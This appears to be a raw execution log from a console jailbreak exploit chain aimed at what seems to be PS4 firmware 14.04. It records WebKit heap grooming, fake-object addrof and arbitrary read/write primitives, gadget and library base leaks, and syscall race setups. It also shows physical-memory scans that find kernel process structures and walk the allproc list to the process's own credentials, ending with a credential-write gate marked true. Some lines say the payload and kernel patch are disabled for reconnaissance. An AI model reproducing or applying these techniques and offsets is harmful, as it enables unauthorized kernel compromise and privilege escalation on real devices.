+21:48:29	AA42-R1-HUNT	exact proc hunt over 148 populated pages in physical order (of 148), 8-byte stride, stopping at 4 confirmed procs or 25000 ms
+21:48:30	AA43-R-PROC	struct proc at physical 0x5274000 pid 4 ucred 0xffffb63a0422fa00 vmspace 0xffffffffdffdae70 next 0xffffb63a05274b68 prev 0xffffb63a0427eda0
+21:48:30	AA44-R-PROC	struct proc at physical 0x5274b68 pid 3 ucred 0xffffb63a0422fa00 vmspace 0xffffffffdffdae70 next 0xffffb63a052756d0 prev 0xffffb63a05274000
+21:48:30	AA45-R-PROC	struct proc at physical 0x52756d0 pid 2 ucred 0xffffb63a0422fa00 vmspace 0xffffffffdffdae70 next 0xffffb63a04278000 prev 0xffffb63a05274b68
+21:48:30	AA46-R-PROC	struct proc at physical 0x5276238 pid 21 ucred 0xffffb63a0422fa00 vmspace 0xffffffffdffdae70 next 0xffffb63a05276da0 prev 0xffffb63a060cada0
+21:48:30	AA47-R-PROC	struct proc at physical 0x5276da0 pid 20 ucred 0xffffb63a0422fa00 vmspace 0xffffffffdffdae70 next 0xffffb63a05c20000 prev 0xffffb63a05276238
+21:48:30	AA48-R1-ENOUGH	stopped after 8 pages with 5 confirmed procs
+21:48:30	AA49-R1-DONE	exact proc hunt: 68456 reads, 3443 DMAP qwords, 0 edge-skipped, 0 recheck failures, in 1801 ms => 5 CONFIRMED struct proc
+21:48:31	AA50-R-WIN	mapped 16 pages at physical 0x4200000..0x42fffff -> 0x200000000 (ndesc 19, kmax 0x10, VA 272/1472)
+21:48:31	AA51-R-WALK	hop 1: pid 14 at 0x4278000 ucred 0xffffb63a0422fa00 next 0xffffb63a04278b68
+21:48:31	AA52-R-WALK	hop 2: pid 13 at 0x4278b68 ucred 0xffffb63a0422fa00 next 0xffffb63a042796d0
+21:48:31	AA53-R-WALK	hop 3: pid 12 at 0x42796d0 ucred 0xffffb63a0422fa00 next 0xffffb63a0427a238
+21:48:31	AA54-R-WALK	hop 4: pid 11 at 0x427a238 ucred 0xffffb63a0422fa00 next 0xffffb63a0427ada0
+21:48:31	AA55-R-WALK	hop 5: pid 1 at 0x427ada0 ucred 0xffffb63a06260400 next 0xffffb63a0427c000
+21:48:31	AA56-R-WALK	hop 6: pid 10 at 0x427c000 ucred 0xffffb63a0422fa00 next 0xffffffffdffda308
+21:48:31	AA57-R-WIN	mapped 16 pages at physical 0x5200000..0x52fffff -> 0x200000000 (ndesc 19, kmax 0x14, VA 288/1472)
+21:48:31	AA58-R-BACK	back hop 1: pid 3 at 0x5274b68 ucred 0xffffb63a0422fa00 prev 0xffffb63a05274000 (VA 288/1472)
+21:48:31	AA59-R-BACK	back hop 2: pid 4 at 0x5274000 ucred 0xffffb63a0422fa00 prev 0xffffb63a0427eda0 (VA 288/1472)
+21:48:31	AA60-R-BACK	back hop 3: pid 5 at 0x427eda0 ucred 0xffffb63a0422fa00 prev 0xffffb63a0427e238 (VA 288/1472)
+21:48:31	AA61-R-BACK	back hop 4: pid 6 at 0x427e238 ucred 0xffffb63a0422fa00 prev 0xffffb63a0427d6d0 (VA 288/1472)
+21:48:31	AA62-R-BACK	back hop 5: pid 7 at 0x427d6d0 ucred 0xffffb63a0422fa00 prev 0xffffb63a0427cb68 (VA 288/1472)
+21:48:31	AA63-R-BACK	back hop 6: pid 8 at 0x427cb68 ucred 0xffffb63a0422fa00 prev 0xffffb63a05c24000 (VA 288/1472)
+21:48:31	AA64-R-WIN	mapped 16 pages at physical 0x5c00000..0x5cfffff -> 0x200000000 (ndesc 19, kmax 0x17, VA 304/1472)
+21:48:31	AA65-R-BACK	back hop 7: pid 9 at 0x5c24000 ucred 0xffffb63a0422fa00 prev 0xffffb63a05c22da0 (VA 304/1472)
+21:48:31	AA66-R-BACK	back hop 8: pid 15 at 0x5c22da0 ucred 0xffffb63a0422fa00 prev 0xffffb63a05c22238 (VA 304/1472)
+21:48:31	AA67-R-WIN	mapped 16 pages at physical 0x6000000..0x60fffff -> 0x200000000 (ndesc 19, kmax 0x18, VA 320/1472)
+21:48:31	AA68-R-BACK	back hop 16: pid 23 at 0x60ca238 ucred 0xffffb63a0422fa00 prev 0xffffb63a060c96d0 (VA 320/1472)
+21:48:31	AA69-R-WIN	mapped 16 pages at physical 0x6100000..0x61fffff -> 0x200000000 (ndesc 19, kmax 0x18, VA 336/1472)
+21:48:31	AA70-R-BACK	back hop 24: pid 31 at 0x610eda0 ucred 0xffffb63a0422fa00 prev 0xffffb63a0610e238 (VA 336/1472)
+21:48:31	AA71-R-WIN	mapped 16 pages at physical 0x6300000..0x63fffff -> 0x200000000 (ndesc 20, kmax 0x19, VA 352/1472)
+21:48:31	AA72-R-WIN	mapped 16 pages at physical 0x7100000..0x71fffff -> 0x200000000 (ndesc 19, kmax 0x1c, VA 368/1472)
+21:48:31	AA73-R-BACK	back hop 32: pid 40 at 0x63d56d0 ucred 0xffffb63a072bca00 prev 0xffffb63a07368000 (VA 368/1472)
+21:48:31	AA74-R-WIN	mapped 16 pages at physical 0x7300000..0x73fffff -> 0x200000000 (ndesc 20, kmax 0x1d, VA 384/1472)
+21:48:31	AA75-R-WIN	mapped 16 pages at physical 0x30300000..0x303fffff -> 0x200000000 (ndesc 20, kmax 0xc1, VA 400/1472)
+21:48:31	AA76-R-BACK	back hop 40: pid 48 at 0x30332da0 ucred 0xffffb63a300fd200 prev 0xffffb63a30382da0 (VA 400/1472)
+21:48:31	AA77-R-WIN	mapped 16 pages at physical 0x30500000..0x305fffff -> 0x200000000 (ndesc 19, kmax 0xc1, VA 416/1472)
+21:48:31	AA78-R-BACK	back hop 48: pid 56 at 0x305bc000 ucred 0xffffb63a3059d400 prev 0xffffb63a07174b68 (VA 416/1472)
+21:48:31	AA79-R-BACK	back hop 55: pid 69 at 0x6108b68 ucred 0xffffb63a308efc00 prev 0xffffffffdffd8538 (VA 416/1472)
+21:48:31	AA80-R-HEAD	list head is pid 69 at 0x6108b68; its le_prev is 0xffffffffdffd8538 => &allproc
+21:48:31	AA81-R-BACK-PIDS	backward pid chain from the seed toward the head: 3 4 5 6 7 8 9 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 67 68 69
+21:48:31	AA82-R-BACK-DONE	56 backward hops; &allproc = 0xffffffffdffd8538; reached &allproc at 0xffffffffdffd8538 after 56 hops
+21:48:31	AA83-R-UCRED-SHARE	our ucred 0xffffb63a308efc00 is shared with 0 other known proc(s)
+21:48:31	AA84-R-WALK-DONE	7 hops, 10 16-page windows, 62 procs known, ours FOUND pid 69 at 0x6108b68; halted: reached the end of allproc after 7 hops
+21:48:31	AA85-R-GLOBALS	slide 0x5c2b0000 => proc0 0xffffffffdffda308 vmspace0 0xffffffffdffdae70 prison0 0xffffffffdff0c110 (all four are xrefd together by proc0_init sub_FFFFFFFF822485D0 at those exact link addresses)
+21:48:31	AA86-R-SLIDE	&allproc runtime 0xffffffffdffd8538 link 0xffffffff83d28538 => SLIDE 0x5c2b0000, text base 0xffffffffde4b0000, 2 MiB aligned false
+21:48:31	AA87-R-UCRED-MAP	our ucred physical 0x308efc00 -> page 0x308e0000 + 0xfc00; mapped at 0x200000000
+21:48:31	AA88-R-UCRED	cr_ref 0x77 uid 0x1 ruid 0x1 svuid 0x1 ngroups 0x1 rgid 0x1 svgid 0x1 authid 0x38000000:0x10000011 +0x60 0x0
+21:48:31	AA89-R-GATES	authid true uid111 true ids111 true ptrs true zero true pid true ref true solo true => WRITE true  [cred+0x60 0x0 +0x64 0x20000380 +0x68 0xff00 +0x6c 0x80000000]
+
+=== run 2026-12-16T21:49:20 ===
+ARTIFACT-SHA256	h.html	b7bce409f2098482eb108faa7cbdcd74c66f3b0452696f3c20d2c9a2496b1b25
+ARTIFACT-SHA256	chain_afunix.js	6382c9490bea8a58881db576d644577dac106ccf8b7f19ad2ab9973a0aa38aff
+ARTIFACT-SHA256	core.js	3acf7e09988f10f800ca22bac1d4965b89ebb5ce2da4850089918fd1a457df4e
+ARTIFACT-SHA256	mem.js	4a1b688e8061372bc8400e911c8e191b7e19e4b6286dcdeb3eef4971c5168a22
+ARTIFACT-SHA256	int64.js	a79a3334a3f2c75b9a238ab1093796e326251c97ac5d02663eae5b14bf80f652
+ARTIFACT-SHA256	ps4_offsets.js	416100c1ea785758e5a2fbae728307a194c63c53f4f9d891751a2a72eeeda9d2
+ARTIFACT-SHA256	fw14_patch_kexec_1404.js	00544a41a9aa178b50a3aedc2debd01a95d9115b2d5ae97566c66752ed712f5c
+ARTIFACT-SHA256	patches/1404patch.bin	d6ca7c6f6f7a68a4b8e3c2e58127bc1ee25de71fb12f5ff72445c73fc7eedd3c
+ARTIFACT-SHA256	stages/01_fire_bh.js	5c4dd0da8bebb05a4521a6fd739bdfe3a7ae53e4e4c8d9012e39b0474c2cc2e4
+ARTIFACT-SHA256	stages/02_hen_def.js	81df8cf3d985137350435258e16cec9edb405825dc97f05f1a1b8a9d8b6eefe8
+ARTIFACT-SHA256	payload.bin	0fc404c5ab432fc5260c738617875e86af4d4d92f60071185484504fe0eee9aa
+21:52:21	H1-SAFE-MODE	WebProcess userland evidence only; patch/payload fetch disabled
+21:52:21	KPATCH-BLOB	NOT LOADED (patches/1404.bin) -- stage 9 will not run
+21:52:21	PAYLOAD-BLOB	NOT LOADED -- stage 10 will not run
+21:52:21	FW	14.04
+21:52:21	FW-ALIAS	14.04 uses the 14.00 offset table (alias_of); all firmware gates compare against 14.00
+21:52:21	FW-STATUS	14.04 -- state=DEVICE-CONFIRMED-2026-12-03 shares=14.00 device=pid=66-uid=1-webkit@80de40000-libkernel@821658000-model=DG1101SKF84HV-read-canary-0x1352a11e-write-canary-0x534f4e59-restored-15/15-gadgets-gated-35/35-stubs-seeded-0-rejected-stub-scan-50/50-307ms-syscall-race-46/46-chain-own-scan-296-stubs-max-677-main-thread-pivot-lands-20104c1c0-EXACT-pass=6-fail=0 device-kern.version=r231040/release_branches/release_14.040-Nov-26-2026-05:25:38 == OUR-IMAGE-EXACTLY-first-time-in-this-project-the-device-build-matches-the-kernel-ELF-in-hand KBASE-LEAK-MEASURED-DEAD=routeLeakProof-x2-and-routeAioImageAnchor(3)-all-rc=0-4104B-13msgs-parseComplete-groom-freed=true-routeWasNextSyscall=true-yet-heap=0-image=0-bases=0 => rt_msg2-bzero(w_tmem)-CONFIRMED-ON-HARDWARE sysctl-allowlist-IDENTICAL-to-14.02-10-open-5-refused image=REAL-14.04-PUP-sha256-f3516f61-kernel-b715b501-webkit=BYTE-IDENTICAL-to-13.50/14.00/14.02-sha256-48fa2ace-70255992B-hashed-from-disk libkernel=J02702003-hash-DIFFERS-but-84-bytes-total-60-are-build-id-digits-in-log-strings-1-is-a-masked-version-immediate-at-rva-33c10-0-mismatches-at-any-used-RVA-35/35-stubs-byte-identical kernel=1404-IMAGE-IN-HAND-BUT-NO-BLOB-kpatch-DISABLED note=BOTH-ENDS-OF-THE-14.02-CHAIN-ARE-CLOSED-ON-14.04-sdma-f_attach-gained-a-kn_fp-check-and-rt_msg2-gained-bzero(w_tmem)-so-the-kbase-leak-is-patched=>USERLAND-AND-RECON-ONLY-this-row-exists-to-READ-the-patches-live-not-to-exploit-them
+21:52:21	SSV-BUILD	[1] k=2-n=512
+21:52:21	ATTEMPT-START	[1] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:52:21	DRY-RUN-PLAN	budget=400 spray=512  -- ARMED: the worker issues a REAL aio_multi_delete
+21:52:21	SSV-BUILT	[1] duplicate-index=2
+21:52:21	SSV-STORE-ENTER	[1] writer-ref=0xfffe
+21:52:21	SSV-STORED	[1] fake-host-and-probe-holder-not-serialized
+21:52:21	ADDROF-PREP-BEGIN	[1] slots=5000000-bytes=40000000
+21:52:22	ADDROF-CARRIER-DONE	[1] host-holder-host-holder
+21:52:22	ADDROF-WRAPPER-READY	[1] wait=50ms
+21:52:22	FAKE-ADDRESS	[1] host=0x200834c80-fake=0x200834c90-delta=0x10
+21:52:22	ADDROF-POINTERS	[1] HOST=0x200834c80-TARGET=0x200834cc0-HOST2=0x200834c80-TARGET2=0x200834cc0
+21:52:22	ADDROF-COPY	[1] chars=924176-source-covered=true
+21:52:22	SSV-GROOM-ENTER	[1] n=512
+21:52:22	ADDROF-RETURNED	[1] slopkit-core-1
+21:52:22	PREDECESSOR-FILLED	[1] qwords=65536-fake=0x200834c90
+21:52:22	SSV-PLACEMENT-MISS	[1] TypeError:Unable to deserialize data.
+21:52:22	AUTO-RETRY-SCHEDULED	[1] reason=placement-throw-next-attempt=2
+21:52:23	ATTEMPT-START	[2] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:52:23	SSV-BUILD	[2] k=2-n=512
+21:52:23	SSV-BUILT	[2] duplicate-index=2
+21:52:23	SSV-STORE-ENTER	[2] writer-ref=0xfffe
+21:52:23	SSV-STORED	[2] fake-host-and-probe-holder-not-serialized
+21:52:23	ADDROF-PREP-BEGIN	[2] slots=5000000-bytes=40000000
+21:52:24	ADDROF-CARRIER-DONE	[2] host-holder-host-holder
+21:52:24	ADDROF-WRAPPER-READY	[2] wait=50ms
+21:52:24	ADDROF-RETURNED	[2] slopkit-core-1
+21:52:24	ADDROF-COPY	[2] chars=924176-source-covered=true
+21:52:24	ADDROF-POINTERS	[2] HOST=0x200834240-TARGET=0x200834280-HOST2=0x200834240-TARGET2=0x200834280
+21:52:24	FAKE-ADDRESS	[2] host=0x200834240-fake=0x200834250-delta=0x10
+21:52:24	SSV-GROOM-ENTER	[2] n=512
+21:52:24	PREDECESSOR-FILLED	[2] qwords=65536-fake=0x200834250
+21:52:24	SSV-PLACEMENT-MISS	[2] TypeError:Unable to deserialize data.
+21:52:24	AUTO-RETRY-SCHEDULED	[2] reason=placement-throw-next-attempt=3
+21:52:25	ATTEMPT-START	[3] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:52:25	SSV-BUILD	[3] k=2-n=512
+21:52:25	SSV-BUILT	[3] duplicate-index=2
+21:52:25	SSV-STORE-ENTER	[3] writer-ref=0xfffe
+21:52:25	SSV-STORED	[3] fake-host-and-probe-holder-not-serialized
+21:52:25	ADDROF-PREP-BEGIN	[3] slots=5000000-bytes=40000000
+21:52:26	ADDROF-CARRIER-DONE	[3] host-holder-host-holder
+21:52:26	ADDROF-WRAPPER-READY	[3] wait=50ms
+21:52:26	ADDROF-RETURNED	[3] slopkit-core-1
+21:52:26	ADDROF-COPY	[3] chars=924176-source-covered=true
+21:52:26	FAKE-ADDRESS	[3] host=0x200834240-fake=0x200834250-delta=0x10
+21:52:26	ADDROF-POINTERS	[3] HOST=0x200834240-TARGET=0x200834280-HOST2=0x200834240-TARGET2=0x200834280
+21:52:26	SSV-GROOM-ENTER	[3] n=512
+21:52:26	PREDECESSOR-FILLED	[3] qwords=65536-fake=0x200834250
+21:52:26	SSV-RETURNED-CLEARED	[3] length=327681-predecessor-cleared=true
+21:52:26	RW-CARRIER	[3] sid=0xbeb0-vector=0x200105600-length=0x100-mode=0x0
+21:52:26	JSC-PROFILE	[3] u8=0x28-u8flags=0x8-mode=0x0-obj=0x18-objflags=0x0-fn=0x1a-fnflags=0xe-nx=0x8-nxflags=0x0
+21:52:26	HOLDER	[3] cell=0x200834280-textarea=0x200c213c8-markerA=0x200c241a0-markerB=0x200c241c0
+21:52:26	RW-HEADER-HEX	[3] b0be0000002808009881c9000200000000561000020000000001000000000000000000000000000058644d61736b2c0a
+21:52:26	READ-PRIMITIVE-PASS	[3] arbitrary-read-established-firmware-offsets-asserted=none
+21:52:26	PAIR-BEGIN	window=256-vector=+16-length=+24-mode=+28
+21:52:26	PAIR-MAIN-RECORD	home=0x200105600-record=0x200105600-len=256-mode=0-sid=0xbeb0
+21:52:26	PAIR-FAKE-BUTTERFLY	host=0x200834240-fake=0x200834250-butterfly=0x0
+21:52:26	PAIR-CELLS	main=0x200c8c220-worker=0x200c8c2e0
+21:52:26	PAIR-MAIN-CELL	fake-m_vector=0x200c8c220-leakval=0x200c8c220-at=0x200834260
+21:52:26	PAIR-IDENTITY-MAIN	at=0x200105640-found=639e1f29d2840b5c-expected=639e1f29d2840b5c-pass=true-home=0x200105600-cell=0x200c8c220-offset=+0x40
+21:52:26	PAIR-WIDENED	length=0xffffffff-mode=0x0
+21:52:26	PROOF-OK	gadget-table-fits-module  15/15 gated
+21:52:26	BASES	webkit=811b68000 libkernel=833d4c000
+21:52:26	PROOF-OK	5-argument-calls-possible-pop-r8
+21:52:26	PAIR-IDENTITY-WORKER	at=0x2008ea220-found=9e3779b97f4a7c15-expected=9e3779b97f4a7c15-pass=true-vector=0x2008ea200-cell=0x200c8c2e0-offset=+0x20
+21:52:26	PRIMITIVE-OK	
+21:52:26	PAIR-UP	main=0x200c8c220-worker=0x200c8c2e0-home=0x200105600-mode=0x0-sid=0xbeb0-released=13-history-cleared=true
+21:52:26	PAIR-IDENTITY	main-cell=proved-main-buffer=proved-worker=proved
+21:52:26	PAIR-RELEASE	next=release-fake-cell-and-debris
+0x200c8c2e0
+21:52:26	STUB-TABLE	seeded=35/35 rejected=0
+21:52:26	PAIR-COMMIT	main=0x200c8c220-worker=0x200c8c2e0-next=aim-without-restore
+21:52:26	PAIR-WORKER-HEADER	sid=0xbeb0-vector=0x2008ea200-len=256-mode=0-butterfly=0x200c981f8
+21:52:27	STUB-SCAN	50/50 in 316 ms
+21:52:27	PROOF-OK	syscall-race-needs-plain-stub  46/46
+21:52:27	STAGE9-STUBS	mmap=stub  jitshm_create=stub  jitshm_alias=stub  kexec=stub
+21:52:27	PROOF-OK	chain-contexts-round-tripped
+21:52:27	PROOF-OK	main-thread-pivot-lands  203f3c600 want 203f3c600
+21:52:27	PID	63
+21:52:27	REPL-WORKER	wired; worker pid=63
+21:52:27	REPL	UP. SAFE: h1Proof() scmPeekProof() hrtMaskProof() hrtSignalBlockProof() hrtClockProof() hrtTscDeadlineProof() hrtTscHandoffProof() hrtSerializedTscProof() hrtNativeBranchProof() hrtA4FailClosedStructuralProof() hrtA4DispatchGuardProof(64,6) hrtUmaKnoteRefillProof(258,6) hrtUserKeventSignalProof() hrtA5SelectNearDeadline(485) hrtA5WaitWindowProof(832,6,7) hrtNativePacerProof(720) hrtRealtimeRetPacerProof(60000,6,7) hrtRealtimeMemcmpPacerProof(128,6,9) hrtRealtimePausePacerProof(0,6,3) hrtWorkerPausePathProof(0) hrtMainPauseCompositionProof(0,0,0) hrtAffinityPausePhaseProof(12968,540,256) hrtNativeRealtimePausePhaseProof(12968,540,61,1) hrtPinnedPausePhaseProof(12968,540,256,9) hrtPinnedPacerProof(600) hrtRealtimePacerProof(654,6) hrtReachProof() hrtDirectedSignalProof() hrtWaitSignalProof() | JIT-TSC DISABLED; JIT679 STAGED: jitCreateTxnStatus() jit679TxnStatus() jit679StaticProof() jitCreateCloseProof() jit679DisarmWorkerProof() jit679AliasMapProof() jit679NullProbe() | A4 FAIL-CLOSED FW13.00 LIVE ARMED; EMPIRICAL TIMING GUARD REQUIRED | research: timeOp0(id) roleSwap(id,spin) | KLEAK (read-only sysctl, no race/UAF/kernel-write): kleakSweep({rounds:3}) kleakDump(0) | ROUTE-KLEAK (read-only; normal AIO free/reuse image anchor): routeLeakProof() routeAioImageAnchor() routeAioMagazineAnchor() | A5 UAF-WITNESS DIAGNOSTIC (no arbitrary R/W claim; reboot if ambiguous): hrtA5PendingSignalWriteProof("ONE-A5-PENDING-WRITE",832,6,7) scanRace(baseId,[spins]) raceDce(id,spin) | rOpen(n) rSpray(lo,hi) rFree() reclaimLeak(id,spin,lo,hi) | UDP512 DEVICE-CONFIRMED/NORMAL-GROOM-NOT-UAF: u512Open(n) u512Spray(len,lo,hi) u512Hole(start,step) u512Status() u512Close()
+21:52:28	AA1-BOOT	fire AP starting, scanning veneers
+21:52:29	AA2-OPTIONAL	optional veneers present [3 23 25 96 100 188 203 204 272] absent []
+21:52:29	AA3-MAP	enumerating free dmem runs by bisection (largest-first ioctl)
+21:52:29	AA4-MAP-OK	2 runs, 1661 blocks free, largest 1632; lowest 0x43+29 (0x43+29 0xea0+1632)
+21:52:29	AA5-GATE-REGION	free 0x60000..0x602bf (704 blocks) => q 0x41..0x4b, prime must be in 0x1040..0x12ff
+21:52:29	AA6-PLAN-OK	q=0x41 Z=0x1040 idxA=0x1800 ORD0=0xea0 gates 1/1
+21:52:29	AA7-NEIGHBOURHOOD	44 pools opened and kept open; first fd 7 last fd 50
+21:52:29	AA8-PAIR	pair 1 forward begins
+21:52:29	AA9-POOLS	pair 1 A=51 V=52 W=53 W counters 0x0,0x0,0x0,0x0
+21:52:29	AA10-PRIMED	pair 1 V primed 0x0,0x1,0x0,0x0
+21:52:30	AA11-MMAP-SMALL	pair 1 A ascending  0x200000:ok  => len 0x200000 at 0x209e00000
+21:52:30	AA12-A-654	pair 1 about to 654 A at 0x209e00000 len 0x20000
+21:52:30	AA13-A-READY	pair 1 marker 0xa0de0001 at Ava+0x400
+21:52:30	AA14-GATE-IMPORT	pair 1 OOB import H=0x2600010000 -> A+0x14278 = V+0x278 bit 0x1
+21:52:30	AA15-GATE-DONE	pair 1 plant issued, A 0x1,0x0,0x2,0x1
+21:52:30	AA16-MMAP-LADDER	pair 1 V floor 0x13f0000  0x1400000:ok  => len 0x1400000 at 0x20a000000
+21:52:30	AA17-V-654	pair 1 about to 654 V at 0x20a000000 len 0x13f0000 -- this consumes the planted bit if V is at A+0x14000
+21:52:30	AA18-V-654-DONE	pair 1 rc 0 V 0x0,0x0,0x13f,0x1
+21:52:30	AA19-GATE-VERDICT	pair 1 lanes 0/1/2/3/4/5/6/7 GATE=true
+21:52:30	AA20-WPRE-LADDER	blockpool mmap ladder 0x5c00000:ok => len 0x5c00000, re-aim budget 1216 blocks (76 16-page windows)
+21:52:30	AA21-WPRE	W imported 1 real block at 0xfdf, mmap 0x20b400000 (len 0x5c00000), counters 0x1,0x0,0x0,0x0 -> 0x0,0x0,0x0,0x1
+21:52:30	AA22-WRAP-655	driving 826289E0 with 311 descriptors 0x1005edd0..0x1005eea8 via 655 on 0x200000000 len 0x1370000 -- sets bits 0x10..0x3F of [W+0x30]
+21:52:30	AA23-TRIPLE-DONE	rc655 0 W before 0x0,0x0,0x0,0x0 after 0x100,0x0,0x0,0x1
+21:52:30	AA24-FREEB-GATE	W counters 0x100,0x0,0x0,0x1 -- freeB want 0x100 got 0x100 FORGED=true
+21:52:30	AA25-SWEEP-654	ONE 654 for all 256 blocks at 0x20b400000 len 0x1000000 -- physical 0x5200000..0x61f0000 at 0.0625 MiB spacing
+21:52:30	AA26-WMAP-GATE	sweep len 0x1000000 vs W mmap len 0x5c00000 COVERS=true
+21:52:30	AA27-SWEEP-654-DONE	rc 0 W 0x0,0x0,0x100,0x1
+21:52:30	AA28-SCAN-PROGRESS	scanned 64/256 slots (4 MiB, through 0x55f0000), cred 0 elf 0 dmap 0, 424 ms
+21:52:30	AA29-ELF-HIT	probe 71 physical 0x5670000 +0x120 | 0x464c457f,0x9010102,0x0,0x0,0x3efe10,0x1,0xbc00,0x0
+21:52:31	AA30-SCAN-PROGRESS	scanned 128/256 slots (8 MiB, through 0x59f0000), cred 0 elf 1 dmap 0, 906 ms
+21:52:31	AA31-SCAN-PROGRESS	scanned 192/256 slots (12 MiB, through 0x5df0000), cred 0 elf 1 dmap 0, 1354 ms
+21:52:31	AA32-ELF-HIT	probe 208 physical 0x5f00000 +0x260 | 0x464c457f,0x10101,0x0,0x0,0x6670002,0x1,0x0,0x34
+21:52:32	AA33-SCAN-PROGRESS	scanned 256/256 slots (16 MiB, through 0x61f0000), cred 0 elf 2 dmap 0, 1845 ms
+21:52:32	AA34-P2-START	pass 2 over 4 of 175 populated pages (256 probed), 32768 reads, dropped 171 -- DMAP base derivation only
+21:52:33	AA35-P2-DONE	pass 2: 4 pages, 32768 reads in 1207 ms (27148/s); 2 distinct canonical high halves; top 0xffffffff x10621; DMAP candidate 0xffff8688 x543; TEXT 144 distinct lows; SELFREF 0; AUTHID hits 0
+21:52:33	AA36-P2-HIST	top halves: 0xffffffffx10621 0xffff8688x543
+21:52:33	AA37-P2-TEXT	top text lows: 0xa2dcba48x10406 0xa26760a8x6 0xa265ef70x5 0xa265ef50x5 0xa136e10bx5 0xa2726308x5 0xa136e0fex5 0xa2726e70x5 0xa27270f0x5 0xa2122c30x5
+21:52:33	AA38-SCAN-DONE	65536 reads in 3143 ms over 0x0..0x61f0000 at 0x10000 spacing; KERNEL HITS 0 [] agreed=null; CRED 0 VERIFIED []; ELF 2; DMAP ptrs 0
+21:52:33	AA39-NONZERO-MAP	pages with content 0x5220000:256 0x5230000:256 0x5270000:256 0x5280000:256 0x5290000:256 0x52c0000:256 0x52d0000:256 0x5660000:256 0x57e0000:256 0x57f0000:256 0x5810000:256 0x5880000:256 0x5890000:256 0x58a0000:256 0x58b0000:256 0x58c0000:256 0x58d0000:256 0x58e0000:256 0x58f0000:256 0x5960000:256 0x5990000:256 0x5a10000:256 0x5ab0000:256 0x5b30000:256
+21:52:33	AA40-DMAP-DENSITY	top pages 
+21:52:33	AA41-R0-DMAP	DMAP high half for THIS boot 0xffff8688 from 0xffff8688 (histogram top, NOT self-referential -- weaker)
+21:52:33	AA42-R1-PID	our pid is 63
+21:52:33	AA43-R1-HUNT	exact proc hunt over 175 populated pages in physical order (of 175), 8-byte stride, stopping at 4 confirmed procs or 25000 ms
+21:52:35	AA44-R-PROC	struct proc at physical 0x5274000 pid 4 ucred 0xffff86880422fa00 vmspace 0xffffffffa2726e70 next 0xffff868805274b68 prev 0xffff86880427eda0
+21:52:35	AA45-R-PROC	struct proc at physical 0x5274b68 pid 3 ucred 0xffff86880422fa00 vmspace 0xffffffffa2726e70 next 0xffff8688052756d0 prev 0xffff868805274000
+21:52:35	AA46-R-PROC	struct proc at physical 0x52756d0 pid 2 ucred 0xffff86880422fa00 vmspace 0xffffffffa2726e70 next 0xffff868804278000 prev 0xffff868805274b68
+21:52:35	AA47-R-PROC	struct proc at physical 0x5276238 pid 21 ucred 0xffff86880422fa00 vmspace 0xffffffffa2726e70 next 0xffff868805276da0 prev 0xffff86880599ada0
+21:52:35	AA48-R-PROC	struct proc at physical 0x5276da0 pid 20 ucred 0xffff86880422fa00 vmspace 0xffffffffa2726e70 next 0xffff868805720000 prev 0xffff868805276238
+21:52:35	AA49-R1-ENOUGH	stopped after 8 pages with 5 confirmed procs
+21:52:35	AA50-R1-DONE	exact proc hunt: 68456 reads, 3586 DMAP qwords, 0 edge-skipped, 0 recheck failures, in 1795 ms => 5 CONFIRMED struct proc
+21:52:35	AA51-R-WIN	mapped 16 pages at physical 0x4200000..0x42fffff -> 0x200000000 (ndesc 19, kmax 0x10, VA 272/1472)
+21:52:35	AA52-R-WALK	hop 1: pid 14 at 0x4278000 ucred 0xffff86880422fa00 next 0xffff868804278b68
+21:52:35	AA53-R-WALK	hop 2: pid 13 at 0x4278b68 ucred 0xffff86880422fa00 next 0xffff8688042796d0
+21:52:35	AA54-R-WALK	hop 3: pid 12 at 0x42796d0 ucred 0xffff86880422fa00 next 0xffff86880427a238
+21:52:35	AA55-R-WALK	hop 4: pid 11 at 0x427a238 ucred 0xffff86880422fa00 next 0xffff86880427ada0
+21:52:35	AA56-R-WALK	hop 5: pid 1 at 0x427ada0 ucred 0xffff86880602a800 next 0xffff86880427c000
+21:52:35	AA57-R-WALK	hop 6: pid 10 at 0x427c000 ucred 0xffff86880422fa00 next 0xffffffffa2726308
+21:52:35	AA58-R-WIN	mapped 16 pages at physical 0x5200000..0x52fffff -> 0x200000000 (ndesc 19, kmax 0x14, VA 288/1472)
+21:52:35	AA59-R-BACK	back hop 1: pid 3 at 0x5274b68 ucred 0xffff86880422fa00 prev 0xffff868805274000 (VA 288/1472)
+21:52:35	AA60-R-BACK	back hop 2: pid 4 at 0x5274000 ucred 0xffff86880422fa00 prev 0xffff86880427eda0 (VA 288/1472)
+21:52:35	AA61-R-BACK	back hop 3: pid 5 at 0x427eda0 ucred 0xffff86880422fa00 prev 0xffff86880427e238 (VA 288/1472)
+21:52:35	AA62-R-BACK	back hop 4: pid 6 at 0x427e238 ucred 0xffff86880422fa00 prev 0xffff86880427d6d0 (VA 288/1472)
+21:52:35	AA63-R-BACK	back hop 5: pid 7 at 0x427d6d0 ucred 0xffff86880422fa00 prev 0xffff86880427cb68 (VA 288/1472)
+21:52:35	AA64-R-BACK	back hop 6: pid 8 at 0x427cb68 ucred 0xffff86880422fa00 prev 0xffff868805724000 (VA 288/1472)
+21:52:35	AA65-R-WIN	mapped 16 pages at physical 0x5700000..0x57fffff -> 0x200000000 (ndesc 20, kmax 0x16, VA 304/1472)
+21:52:35	AA66-R-BACK	back hop 7: pid 9 at 0x5724000 ucred 0xffff86880422fa00 prev 0xffff868805722da0 (VA 304/1472)
+21:52:35	AA67-R-BACK	back hop 8: pid 15 at 0x5722da0 ucred 0xffff86880422fa00 prev 0xffff868805722238 (VA 304/1472)
+21:52:35	AA68-R-WIN	mapped 16 pages at physical 0x5900000..0x59fffff -> 0x200000000 (ndesc 19, kmax 0x16, VA 320/1472)
+21:52:35	AA69-R-BACK	back hop 16: pid 23 at 0x599a238 ucred 0xffff86880422fa00 prev 0xffff8688059996d0 (VA 320/1472)
+21:52:35	AA70-R-WIN	mapped 16 pages at physical 0x5a00000..0x5afffff -> 0x200000000 (ndesc 19, kmax 0x16, VA 336/1472)
+21:52:35	AA71-R-BACK	back hop 24: pid 31 at 0x5a1eda0 ucred 0xffff86880422fa00 prev 0xffff868805a1e238 (VA 336/1472)
